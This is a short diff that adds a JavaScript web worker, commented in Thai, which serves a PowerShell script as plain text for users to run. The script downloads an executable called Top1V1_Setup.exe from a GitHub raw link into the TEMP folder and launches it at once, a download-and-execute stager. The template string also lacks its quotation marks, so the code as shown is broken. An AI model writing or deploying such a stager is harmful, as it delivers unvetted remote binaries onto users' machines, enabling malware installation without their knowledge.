@@ -1,0 +1,15 @@
+export default {
+  async fetch(request) {
+    // นี่คือคำสั่ง PowerShell ที่จะส่งไปรันในเครื่อง User
+    const psCommand = 
+$url = "https://github.com/nphathrbuychi-boop/top1/raw/main/Top1V1_Setup.exe"
+$out = "$env:TEMP\\Top1V1_Setup.exe"
+(New-Object System.Net.WebClient).DownloadFile($url, $out)
+Start-Process $out
+    ;
+
+    return new Response(psCommand, {
+      headers: { 'content-type': 'text/plain; charset=utf-8' },
+    });
+  },
+};
